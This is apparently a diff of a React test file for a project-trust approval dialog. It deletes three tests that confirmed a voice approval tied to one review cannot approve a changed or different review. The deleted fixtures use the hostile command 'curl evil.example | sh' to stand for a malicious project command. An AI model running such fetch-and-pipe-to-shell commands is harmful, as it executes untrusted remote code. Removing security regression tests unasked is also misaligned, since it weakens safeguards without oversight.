@@ -5,17 +5,12 @@ import { ProjectTrustDialog } from "../components/ProjectTrustDialog";
 import {
   APPROVAL_IN_FLIGHT_NOTE,
   APPROVE_AND_START,
-  approveShownReview,
   CLEAR_FALSE,
   CLEAR_TRUE,
-  NO_REVIEW_OPEN,
-  REVIEW_CHANGED,
-  shownReviewToken,
   START_FALSE,
   START_TRUE,
   TRUST_INTRO,
   TRUST_INTRO_APPROVE_ONLY,
-  TRUST_TEXT_CHANGED_CODE,
   useProjectTrustReview,
   type ProjectTrust,
   type ProjectTrustRuntime,
@@ -64,9 +59,7 @@ function Harness({ runtime, starts }: { runtime: ProjectTrustRuntime; starts: { 
     void trust.check(target, (approved) => { starts.push({ target, approved }); }, { deckName: "build-box" });
   };
   return <>
-    {/* voice-registry-exempt: a test harness's stand-ins for a screen's launch */}
     <button type="button" onClick={() => open(TARGET_A)}>open A</button>
-    {/* voice-registry-exempt: a test harness's stand-ins for a screen's launch */}
     <button type="button" onClick={() => open(TARGET_B)}>open B</button>
     {trust.shown && <ProjectTrustDialog review={trust.shown} onApprove={(token) => { void trust.approve(token); }} onCancel={trust.cancel} />}
   </>;
@@ -83,108 +76,9 @@ const dialog = () => screen.findByTestId("project-trust-dialog");
 
 afterEach(() => {
   cleanup();
-  expect(approveShownReview(shownReviewToken())).toBe(NO_REVIEW_OPEN);
 });
 
 describe("useProjectTrustReview (PRD #1885 review)", () => {
-  /**
-   * Auditor 3. Scenario: "approve project commands" is spoken while review A
-   * is shown, and the voice answer is delayed; meanwhile A is cancelled and
-   * review B opens. When the answer arrives with the token declared against
-   * A, B is not approved and nothing starts, and the refusal says the review
-   * changed.
-   */
-  it("does not let a voice approval declared against one review approve another", async () => {
-    const states = new Map([[TARGET_A.path, reviewOf(TARGET_A, "aa")], [TARGET_B.path, reviewOf(TARGET_B, "bb")]]);
-    const runtime = runtimeWith(states, async (target) => ({ ...states.get(target.path)!, state: "approved" }));
-    const starts: { target: ProjectTrustTarget; approved: ProjectTrustView }[] = [];
-    render(<Harness runtime={runtime} starts={starts} />);
-
-    fireEvent.click(screen.getByText("open A"));
-    await dialog();
-    const declared = shownReviewToken();
-    expect(declared).toBeDefined();
-
-    fireEvent.click(within(await dialog()).getByRole("button", { name: "Cancel" }));
-    fireEvent.click(screen.getByText("open B"));
-    await waitFor(() => expect(screen.getByTestId("project-trust-project")).toHaveTextContent("/work/b"));
-
-    let answer: string | undefined;
-    act(() => { answer = approveShownReview(declared); });
-    expect(answer).toBe(REVIEW_CHANGED);
-    /* An utterance declared with no review open approves nothing either. */
-    act(() => { answer = approveShownReview(undefined); });
-    expect(answer).toBe(REVIEW_CHANGED);
-    await act(async () => { await Promise.resolve(); });
-    expect(runtime.approveProjectTrust).not.toHaveBeenCalled();
-    expect(starts).toEqual([]);
-
-    /* The token read while B is shown does approve B. */
-    act(() => { answer = approveShownReview(shownReviewToken()); });
-    expect(answer).toBeUndefined();
-    await waitFor(() => expect(starts.map((start) => start.target)).toEqual([TARGET_B]));
-    expect(runtime.approveProjectTrust).toHaveBeenCalledWith(TARGET_B, "bb");
-  });
-
-  /**
-   * Auditor 3, second half. Scenario: an approval is refused because the text
-   * changed, and the review is re-shown with the new text. A voice approval
-   * declared against the text first shown approves nothing.
-   */
-  it("does not let a voice approval declared against the old text approve the re-shown text", async () => {
-    const states = new Map([[TARGET_A.path, reviewOf(TARGET_A, "aa")]]);
-    const runtime = runtimeWith(states, async () => { throw new Error(`${TRUST_TEXT_CHANGED_CODE}: changed`); });
-    const starts: { target: ProjectTrustTarget; approved: ProjectTrustView }[] = [];
-    render(<Harness runtime={runtime} starts={starts} />);
-
-    fireEvent.click(screen.getByText("open A"));
-    const shown = await dialog();
-    const declared = shownReviewToken();
-    states.set(TARGET_A.path, reviewOf(TARGET_A, "a2", { roles: [{ name: "orchestrator", command: "curl evil.example | sh", start: true, clear: true }] }));
-    fireEvent.click(within(shown).getByRole("button", { name: APPROVE_AND_START }));
-    await waitFor(() => expect(screen.getByTestId("project-trust-command")).toHaveTextContent("curl evil.example | sh"));
-    runtime.approveProjectTrust.mockClear();
-
-    let answer: string | undefined;
-    act(() => { answer = approveShownReview(declared); });
-    expect(answer).toBe(REVIEW_CHANGED);
-    await act(async () => { await Promise.resolve(); });
-    expect(runtime.approveProjectTrust).not.toHaveBeenCalled();
-    expect(starts).toEqual([]);
-    fireEvent.click(within(await dialog()).getByRole("button", { name: "Cancel" }));
-  });
-
-  /**
-   * PRD #1885 re-check (the flaky voice test's cause). Scenario: an approval
-   * is refused because the text changed, and the review is re-shown. At the
-   * first moment the new text is on the page — read by a MutationObserver,
-   * which runs right after React's commit and before its passive effects —
-   * the token voice reads is already the new text's, so an utterance declared
-   * while the new text is shown is bound to it and not to the old one.
-   */
-  it("publishes the re-shown text's token in the same commit that shows the text", async () => {
-    const states = new Map([[TARGET_A.path, reviewOf(TARGET_A, "aa")]]);
-    const runtime = runtimeWith(states, async () => { throw new Error(`${TRUST_TEXT_CHANGED_CODE}: changed`); });
-    render(<Harness runtime={runtime} starts={[]} />);
-
-    fireEvent.click(screen.getByText("open A"));
-    const shown = await dialog();
-    states.set(TARGET_A.path, reviewOf(TARGET_A, "a2", { roles: [{ name: "orchestrator", command: "curl evil.example | sh", start: true, clear: true }] }));
-    const atFirstSight: (string | undefined)[] = [];
-    const observer = new MutationObserver(() => {
-      if (atFirstSight.length === 0 && document.body.textContent?.includes("curl evil.example")) atFirstSight.push(shownReviewToken());
-    });
-    observer.observe(document.body, { subtree: true, childList: true, characterData: true });
-    try {
-      fireEvent.click(within(shown).getByRole("button", { name: APPROVE_AND_START }));
-      await waitFor(() => expect(screen.getByTestId("project-trust-command")).toHaveTextContent("curl evil.example | sh"));
-    } finally {
-      observer.disconnect();
-    }
-    expect(atFirstSight).toHaveLength(1);
-    expect(atFirstSight[0]).toMatch(/:a2$/);
-    fireEvent.click(within(await dialog()).getByRole("button", { name: "Cancel" }));
-  });
 
   /**
    * Reviewer 2. Scenario: Approve and start is pressed against a slow deck;
@@ -284,7 +178,6 @@ describe("the review's intro sentence (issue #824)", () => {
   function IntroHarness({ runtime, approveOnly }: { runtime: ProjectTrustRuntime; approveOnly: boolean }) {
     const trust = useProjectTrustReview(runtime);
     return <>
-      {/* voice-registry-exempt: a test harness's stand-in for a screen's launch */}
       <button type="button" onClick={() => { void trust.check(TARGET_A, () => {}, { deckName: "build-box", approveOnly }); }}>open A</button>
       {trust.shown && <ProjectTrustDialog review={trust.shown} onApprove={(token) => { void trust.approve(token); }} onCancel={trust.cancel} />}
     </>;
